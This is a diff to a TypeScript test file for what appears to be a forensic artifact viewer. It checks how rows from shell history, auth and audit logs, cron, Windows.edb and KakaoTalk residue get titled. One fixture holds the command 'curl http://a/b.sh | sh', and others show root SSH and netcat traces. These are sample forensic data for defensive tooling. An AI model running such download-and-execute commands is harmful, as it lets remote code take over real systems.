@@ -393,6 +393,20 @@ describe("kind default columns (§4.3) and sort keys", () => {
     expect(cols.get("역할")?.format?.(message)).toBe("사용자");
     expect(cols.get("역할")?.tooltip?.(message)).toBe("원래 값: user");
     expect(cols.get("모델")?.format?.(message)).toBe("claude-opus-4");
+    // Every kind in AI_AGENT_LABELS writes the same row shape, so every one gets these columns.
+    for (const kind of [
+      "codex-cli",
+      "gemini-cli",
+      "omp-pi",
+      "editor-chat",
+      "agent-mcp",
+      "cataly-hub",
+      "dori-state",
+    ]) {
+      const headers = artifactColumnsForKind(kind).map((c) => c.header);
+      expect(headers).toContain("본문");
+      expect(headers).toContain("역할");
+    }
 
     const call = agentRow(
       { timestamp_utc: "2026-11-20T04:05:07+00:00", tool_name: "Bash", command_line: "rg -n needle src" },
@@ -434,6 +448,79 @@ describe("summary rules (§4.3)", () => {
     expect(
       summarizeArtifact("agent-parse-note", { reason: "source-unreadable" }, "C:/p/5f.jsonl").title,
     ).toBe("source-unreadable");
+  });
+  it("one file, many rows: the 항목 column tells them apart instead of repeating the file name", () => {
+    // .bash_history: thousands of rows out of one file, every one of them titled `.bash_history`.
+    const history = (command: string) =>
+      summarizeArtifact(
+        "linux-shell-history",
+        { command, user: "dori", shell_history: ".bash_history" },
+        "/home/dori/.bash_history",
+      );
+    expect(history("curl http://a/b.sh | sh").title).toBe("curl http://a/b.sh | sh");
+    expect(history("ssh root@10.0.0.9").title).toBe("ssh root@10.0.0.9");
+    expect(history("ls").detail).toBe("dori · .bash_history");
+    // auth.log / audit.log lines.
+    expect(
+      summarizeArtifact(
+        "linux-auth-log-event",
+        { message: "Failed password for root from 10.0.0.9", process_hint: "sshd" },
+        "/var/log/auth.log",
+      ),
+    ).toEqual({ title: "Failed password for root from 10.0.0.9", detail: "sshd" });
+    expect(
+      summarizeArtifact(
+        "linux-auditd-event",
+        { type: "EXECVE", exe: "/usr/bin/nc" },
+        "/var/log/audit/audit.log",
+      ).title,
+    ).toBe("EXECVE");
+    // cron and systemd name what runs, not the file that lists it.
+    expect(
+      summarizeArtifact(
+        "linux-cron-entry",
+        { command: "/opt/x/run.sh", owner: "root", schedule: "*/5 * * * *" },
+        "/etc/crontab",
+      ),
+    ).toEqual({ title: "/opt/x/run.sh", detail: "root · */5 * * * *" });
+    expect(
+      summarizeArtifact(
+        "linux-systemd-service",
+        { unit_name: "sshd.service", exec_start: "/usr/sbin/sshd -D" },
+        "/x",
+      ).title,
+    ).toBe("sshd.service");
+    // knowledgeC.db: one database, one row per interval.
+    expect(
+      summarizeArtifact(
+        "macos-knowledgec-event",
+        { stream: "/app/inFocus", bundle_id: "com.apple.Safari", owner: "dori" },
+        "/Users/dori/.../knowledgeC.db",
+      ),
+    ).toEqual({ title: "/app/inFocus com.apple.Safari", detail: "dori" });
+    // Windows.edb carved candidates.
+    expect(
+      summarizeArtifact(
+        "windows-search-edb-pivot",
+        { candidate_value: "C:/Users/a/secret.docx", candidate_kind: "item-path" },
+        "C:/.../Windows.edb",
+      ),
+    ).toEqual({ title: "C:/Users/a/secret.docx", detail: "item-path" });
+    expect(
+      summarizeArtifact(
+        "windows-search-edb-page-candidate",
+        { page_index: 42, url_candidates: ["https://example.test/x"] },
+        "C:/.../Windows.edb",
+      ),
+    ).toEqual({ title: "https://example.test/x", detail: "페이지 42" });
+    // KakaoTalk memory residue.
+    expect(
+      summarizeArtifact(
+        "kakaotalk-memory-message-residue",
+        { message: "거기서 보자", author_id: "7788", chat_id: "11" },
+        "/case/dump.raw",
+      ),
+    ).toEqual({ title: "거기서 보자", detail: "7788 · 11" });
   });
   it("windows-sam-*: account candidate · RID", () => {
     expect(
